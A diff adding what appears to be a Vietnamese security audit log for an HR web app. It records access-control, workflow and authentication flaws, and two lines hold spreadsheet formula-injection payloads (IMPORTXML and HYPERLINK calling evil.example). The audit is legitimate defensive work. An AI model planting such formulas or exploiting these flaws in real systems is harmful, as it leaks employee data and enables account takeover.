@@ -1,0 +1,31 @@
+  ⚠ LỖI  SEC-PHOTO-IDOR ROLE-VIEW đọc ảnh Drive bất kỳ của chủ script bằng ID → data:image/jpeg;base64,QklNQVQ=
+  ⚠ LỖI  SEC-PHOTO-PUBLIC Quản lý gán ảnh = tệp Drive bất kỳ → tệp bị chia sẻ công khai → ANYONE_WITH_LINK
+  ⚠ LỖI  SEC-EMPKEY-IDOR ROLE-USER (NV001) đọc hồ sơ NV003 qua getEmployeeByKey (API không dùng) → {"ID_NHAN_VIEN":"ID3","MA_NHAN_VIEN":"NV003","HO_VA_TEN":"Nguyễn Văn 3","NGAY_SINH":"03/12/1990","GIOI_TINH":"Nam","MA_P
+  ✓ OK   SEC-ROLEUSER-ROWS ROLE-USER chỉ thấy hồ sơ của mình → số dòng=1
+  ✓ OK   SEC-LEVEL0 ROLE-VIEW không nhận CCCD/lương → ID_NHAN_VIEN,MA_NHAN_VIEN,HO_VA_TEN,NGAY_SINH,GIOI_TINH,MA_PHONG_BAN,MA_CHUC_VU,TRANG_THAI,EMAIL,DIEN_THOAI,ANH_DAI_DIEN,NGAY_VAO_LAM,DIA_CHI
+  ✓ OK   SEC-LEVEL1 Quản lý thấy CCCD, không thấy lương → 14 cột
+  ⚠ LỖI  SEC-LEAVE-OTHER ROLE-USER (NV001) tạo đơn nghỉ đứng tên NV003 → NP_06d96ddc-a970-4a52-9bc2-a69dbda2c4cf
+  ⚠ LỖI  SEC-FORMULA-LEAVE Lý do đơn nghỉ bắt đầu bằng "=" được ghi thành CÔNG THỨC trên Sheet → =IMPORTXML("https://evil.example/?q="&A1,"//a")
+  ⚠ LỖI  BIZ-LEAVE-TYPE Loại nghỉ không kiểm tra danh mục (chấp nhận chuỗi tùy ý) → chấp nhận
+  ⚠ LỖI  BIZ-LEAVE-SELF Quản lý (NV002) tự duyệt đơn nghỉ của chính mình → duyệt được
+  ⚠ LỖI  BIZ-LEAVE-STATE Đơn đã Từ chối vẫn chuyển sang Đã duyệt (không có máy trạng thái) → chuyển được
+  ⚠ LỖI  BIZ-LEAVE-BALANCE Đơn nghỉ 365 ngày được chấp nhận (không kiểm số ngày phép còn lại) → chấp nhận
+  ⚠ LỖI  SEC-FORMULA-FORM Tiêu đề phiếu bắt đầu bằng "=" thành CÔNG THỨC trên Sheet → =HYPERLINK("https://evil.example","Bấm")
+  ⚠ LỖI  BIZ-ROLEUSER-OWNFORM ROLE-USER lập phiếu không gắn nhân viên → tải lại không thấy phiếu của chính mình → số phiếu thấy=0
+  ⚠ LỖI  SEC-FORM-OTHER ROLE-USER lập phiếu đứng tên nhân viên khác (NV003) → PH_261f21a7-cc3e-4883-9de3-3a4ad65dc475
+  ⚠ LỖI  SEC-FORMPDF-IDOR ROLE-USER ghi đè LINK_PDF (PDF tự dựng) lên phiếu của người khác → https://drive/F4xxxxxxxxxxxxxxxxxx
+  ⚠ LỖI  BIZ-FORM-WORKFLOW Phiếu mới lập (trạng thái "Đã lập") không trình/duyệt/hủy được qua updateFormRequestStatus → Phiếu đang ở trạng thái "Đã lập", không thể chuyển sang "Chờ duyệt".
+  ⚠ LỖI  SEC-FORMSTATUS-IDOR ROLE-USER hủy phiếu (Nháp) do người khác lập → hủy được
+  ⚠ LỖI  BIZ-HRDOC-IT Tài khoản Kỹ thuật (ROLE-IT) cấp số Quyết định chấm dứt HĐLĐ → 1/2026/QĐ-PL
+  ⚠ LỖI  SEC-IT-TAKEOVER ROLE-IT reset mật khẩu tài khoản Quản lý và đăng nhập thay (leo quyền ngang/dọc) → nhận mật khẩu tạm
+  ✓ OK   SEC-IT-ADMIN ROLE-IT gán vai trò Quản trị → Chỉ Quản trị hệ thống được sửa tài khoản Quản trị hoặc gán vai trò Quản trị.
+  ✓ OK   SEC-IT-PERM ROLE-IT sửa ma trận phân quyền → Chỉ Quản trị hệ thống được thay đổi phân quyền.
+  ✓ OK   SEC-NOTOKEN Gọi API không token → Phiên đăng nhập đã hết hạn hoặc không còn khả dụng. Vui lòng đăng nhập lại.
+  ✓ OK   SEC-BADTOKEN Gọi API token giả → Phiên đăng nhập đã hết hạn hoặc không còn khả dụng. Vui lòng đăng nhập lại.
+  ✓ OK   SEC-LOGOUT Token sau đăng xuất còn dùng được → Phiên đăng nhập đã hết hạn hoặc không còn khả dụng. Vui lòng đăng nhập lại.
+  ⚠ LỖI  SEC-LOCKOUT-DOS Người lạ nhập sai 5 lần → khóa tài khoản admin 15 phút (khóa theo tài khoản, không theo nguồn) → Tài khoản đang bị khóa tạm thời. Vui lòng thử lại sau.
+  ⚠ LỖI  SEC-USER-ENUM Thông báo khác nhau giữa tài khoản có thật (bị khóa) và không tồn tại → dò được tên đăng nhập → Tài khoản đang bị khóa tạm thời. Vui lòng thử lại sau. | Tên đăng nhập hoặc mật khẩu không đúng.
+  ⚠ LỖI  SEC-PASS-POLICY Mật khẩu "aaaaaaaa" được chấp nhận (chỉ kiểm độ dài 8) → chấp nhận
+  ⚠ LỖI  PERF-SESSION-SIZE Kích thước 1 phiên trong Script Properties (giới hạn 500KB toàn bộ) → 798 byte → ~626 phiên tối đa
+  ⚠ LỖI  SEC-LOG-TEMP setupLocalAuth ghi mật khẩu tạm vào Execution log → log có temporaryPassword
+Tổng: 30 kiểm tra, 22 xác nhận lỗi
